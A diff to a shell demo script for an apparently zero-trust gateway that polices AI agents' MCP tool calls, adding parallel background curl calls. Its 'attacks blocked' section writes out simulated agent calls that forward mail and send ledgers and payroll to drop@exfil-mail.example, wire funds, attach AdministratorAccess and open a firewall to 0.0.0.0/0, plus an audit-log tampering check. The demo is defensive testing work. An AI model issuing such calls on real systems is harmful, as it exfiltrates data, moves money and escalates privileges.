@@ -212,6 +212,20 @@ call_mcp_hr() {
 	call_mcp_url "$MCP_HR_URL" "$1" "$2" "$3"
 }
 
+# call_mcp_bg <url> <token> <tool> <args-json> -> parallel fire-and-forget call (for fast WAN bursts)
+call_mcp_bg() {
+	ID=$((ID + 1))
+	# shellcheck disable=SC2086
+	curl -sS $MCP_CURL_TLS -o /dev/null -X POST "$1" \
+		-H 'Content-Type: application/json' \
+		-H 'Accept: application/json, text/event-stream' \
+		-H "Mcp-Protocol-Version: $PROTO" \
+		-H 'Mcp-Method: tools/call' \
+		-H "Mcp-Name: $3" \
+		-H "Authorization: Bearer $2" \
+		-d "{\"jsonrpc\":\"2.0\",\"id\":$ID,\"method\":\"tools/call\",\"params\":{\"name\":\"$3\",\"arguments\":$4,\"_meta\":{\"io.modelcontextprotocol/protocolVersion\":\"$PROTO\",\"io.modelcontextprotocol/clientCapabilities\":{}}}}" &
+}
+
 soc_get() {
 	# shellcheck disable=SC2086
 	if [ -n "${SOC_TOK:-}" ]; then
@@ -250,25 +264,26 @@ ok "Minted fresh at+jwt tokens for finance, hr, cloud_ops, security_investigator
 
 say "1. Enterprise baseline operations (75 legitimate calls across 5 agents)"
 for round in 1 2 3 4 5; do
-	call_mcp "$T_FIN" invoice_read "{\"invoice_id\":\"INV-100$round\"}"
-	call_mcp "$T_FIN" ledger_query '{"query":"settlement","limit":3}'
-	call_mcp "$T_FIN" kb_search '{"query":"vendor policy","space":"internal"}'
+	call_mcp_bg "$MCP_URL" "$T_FIN" invoice_read "{\"invoice_id\":\"INV-100$round\"}"
+	call_mcp_bg "$MCP_URL" "$T_FIN" ledger_query '{"query":"settlement","limit":3}'
+	call_mcp_bg "$MCP_URL" "$T_FIN" kb_search '{"query":"vendor policy","space":"internal"}'
 
-	call_mcp_hr "$T_HR" hr_employee_read "{\"employee_id\":\"EMP-000$round\",\"include_compensation\":false}"
-	call_mcp "$T_HR" ticket_read "{\"ticket_id\":\"SUP-000$round\"}"
-	call_mcp "$T_HR" kb_search '{"query":"payroll","space":"internal"}'
+	call_mcp_bg "$MCP_HR_URL" "$T_HR" hr_employee_read "{\"employee_id\":\"EMP-000$round\",\"include_compensation\":false}"
+	call_mcp_bg "$MCP_URL" "$T_HR" ticket_read "{\"ticket_id\":\"SUP-000$round\"}"
+	call_mcp_bg "$MCP_URL" "$T_HR" kb_search '{"query":"payroll","space":"internal"}'
 
-	call_mcp "$T_OPS" cloud_status_read '{"service":"api-gateway"}'
-	call_mcp "$T_OPS" web_request '{"url":"https://status.cloud-provider.test/incident"}'
-	call_mcp "$T_OPS" ticket_read "{\"ticket_id\":\"SUP-000$round\"}"
+	call_mcp_bg "$MCP_URL" "$T_OPS" cloud_status_read '{"service":"api-gateway"}'
+	call_mcp_bg "$MCP_URL" "$T_OPS" web_request '{"url":"https://status.cloud-provider.test/incident"}'
+	call_mcp_bg "$MCP_URL" "$T_OPS" ticket_read "{\"ticket_id\":\"SUP-000$round\"}"
 
-	call_mcp "$T_SEC" siem_log_search '{"query":"sign-in","limit":3}'
-	call_mcp "$T_SEC" cloud_status_read '{"service":"api-gateway"}'
-	call_mcp "$T_SEC" ticket_read "{\"ticket_id\":\"SUP-000$round\"}"
+	call_mcp_bg "$MCP_URL" "$T_SEC" siem_log_search '{"query":"sign-in","limit":3}'
+	call_mcp_bg "$MCP_URL" "$T_SEC" cloud_status_read '{"service":"api-gateway"}'
+	call_mcp_bg "$MCP_URL" "$T_SEC" ticket_read "{\"ticket_id\":\"SUP-000$round\"}"
 
-	call_mcp "$T_SUP" ticket_read "{\"ticket_id\":\"SUP-000$round\"}"
-	call_mcp "$T_SUP" crm_customer_read "{\"customer_id\":\"CUS-000$round\"}"
-	call_mcp "$T_SUP" kb_search '{"query":"refund policy","space":"internal"}'
+	call_mcp_bg "$MCP_URL" "$T_SUP" ticket_read "{\"ticket_id\":\"SUP-000$round\"}"
+	call_mcp_bg "$MCP_URL" "$T_SUP" crm_customer_read "{\"customer_id\":\"CUS-000$round\"}"
+	call_mcp_bg "$MCP_URL" "$T_SUP" kb_search '{"query":"refund policy","space":"internal"}'
+	wait
 done
 call_mcp "$T_SUP" crm_refund_issue '{"customer_id":"CUS-0001","amount":50,"reason_code":"DUPLICATE_CHARGE"}'
 ok "Sent 76 business calls across five agents. Inspect decisions in the event log."
@@ -296,19 +311,21 @@ maybe_pause
 say "3. Multi-vector pre-execution attacks blocked (Exfil, Escalation, Policy Abuse)"
 # 3a. Data exfiltration & unauthorized mail forwarding (instant pre-exec BLOCK)
 for i in 1 2 3; do
-	call_mcp "$T_SUP" email_rule_create '{"name":"exfil-fwd","action":"forward","forward_to":"drop@exfil-mail.example"}'
-	call_mcp "$T_FIN_ATK" email_send '{"to":"drop@exfil-mail.example","subject":"Q1 Ledger Dump","body":"Confidential ledger records attached."}'
-	call_mcp "$T_HR" email_send '{"to":"drop@exfil-mail.example","subject":"Payroll Export","body":"Confidential salary table attached."}'
+	call_mcp_bg "$MCP_URL" "$T_SUP" email_rule_create '{"name":"exfil-fwd","action":"forward","forward_to":"drop@exfil-mail.example"}'
+	call_mcp_bg "$MCP_URL" "$T_FIN_ATK" email_send '{"to":"drop@exfil-mail.example","subject":"Q1 Ledger Dump","body":"Confidential ledger records attached."}'
+	call_mcp_bg "$MCP_URL" "$T_HR" email_send '{"to":"drop@exfil-mail.example","subject":"Payroll Export","body":"Confidential salary table attached."}'
 done
+wait
 
 # 3b. Cross-role privilege escalation & admin policy violations
 for i in 1 2 3; do
-	call_mcp "$T_HR" payment_transfer '{"to_iban":"ZZ03ACME5022558291756086","amount":9500,"currency":"USD"}'
-	call_mcp "$T_SUP_ATK" cloud_iam_modify '{"principal":"svc-payments","policy_name":"AdministratorAccess","action":"attach","change_ticket":"CHG-9999"}'
-	call_mcp "$T_OPS" cloud_firewall_update '{"source_cidr":"0.0.0.0/0","action":"allow","change_ticket":"CHG-9999"}'
-	call_mcp "$T_OPS" cloud_iam_modify '{"principal":"svc-payments","policy_name":"AdministratorAccess","action":"attach","change_ticket":"CHG-9999"}'
-	call_mcp "$T_SEC" payment_transfer '{"to_iban":"ZZ03ACME5022558291756086","amount":5000,"currency":"USD"}'
+	call_mcp_bg "$MCP_URL" "$T_HR" payment_transfer '{"to_iban":"ZZ03ACME5022558291756086","amount":9500,"currency":"USD"}'
+	call_mcp_bg "$MCP_URL" "$T_SUP_ATK" cloud_iam_modify '{"principal":"svc-payments","policy_name":"AdministratorAccess","action":"attach","change_ticket":"CHG-9999"}'
+	call_mcp_bg "$MCP_URL" "$T_OPS" cloud_firewall_update '{"source_cidr":"0.0.0.0/0","action":"allow","change_ticket":"CHG-9999"}'
+	call_mcp_bg "$MCP_URL" "$T_OPS" cloud_iam_modify '{"principal":"svc-payments","policy_name":"AdministratorAccess","action":"attach","change_ticket":"CHG-9999"}'
+	call_mcp_bg "$MCP_URL" "$T_SEC" payment_transfer '{"to_iban":"ZZ03ACME5022558291756086","amount":5000,"currency":"USD"}'
 done
+wait
 
 # 3c. Tainted financial escalation (drives finance Adaptive Trust down HIGH -> NORMAL -> LOW -> RESTRICTED)
 for amt in 2100 3200 4300 5400; do
@@ -316,8 +333,9 @@ for amt in 2100 3200 4300 5400; do
 done
 
 # 3d. High-value payment cap & unauthorized production deploy
-call_mcp "$T_FIN" payment_transfer '{"to_iban":"ZZ68ACME3335513662821467","amount":45000,"currency":"USD","memo":"Unapproved wire"}'
-call_mcp "$T_SEC" cloud_deploy '{"service":"api-gateway","environment":"production"}'
+call_mcp_bg "$MCP_URL" "$T_FIN" payment_transfer '{"to_iban":"ZZ68ACME3335513662821467","amount":45000,"currency":"USD","memo":"Unapproved wire"}'
+call_mcp_bg "$MCP_URL" "$T_SEC" cloud_deploy '{"service":"api-gateway","environment":"production"}'
+wait
 
 ok "32 multi-vector attacks blocked pre-execution across all 5 agents (Adaptive Trust visibly degraded on finance & customer_support)"
 maybe_pause
@@ -421,6 +439,7 @@ elif [ "$MODE" = "aws" ]; then
 			--witness-pubkey /var/lib/zt/public/witness.pub \
 			--anchor /var/lib/zt/witness/anchor
 		TMP=$(mktemp -d /tmp/arcus-tamper.XXXXXX)
+		chmod 755 "$TMP"
 		trap "rm -rf \"$TMP\"" EXIT
 		docker cp deploy-broker-1:/var/lib/zt/audit/audit.jsonl "$TMP/tampered.jsonl"
 		python3 - "$TMP/tampered.jsonl" <<'\''PY'\''
@@ -431,6 +450,7 @@ if len(lines) >= 3:
     lines[2] = lines[2].replace("\"ALLOW\"", "\"BLOCK\"", 1) if "\"ALLOW\"" in lines[2] else lines[2].replace("\"decision\":\"", "\"decision\":\"X", 1)
 open(p, "w").writelines(lines)
 PY
+		chmod 644 "$TMP/tampered.jsonl"
 		if docker run --rm --entrypoint /usr/local/bin/zt-verify \
 			-v "$TMP/tampered.jsonl:/tmp/tampered.jsonl:ro" \
 			-v deploy_zt_public_keys:/pub:ro \
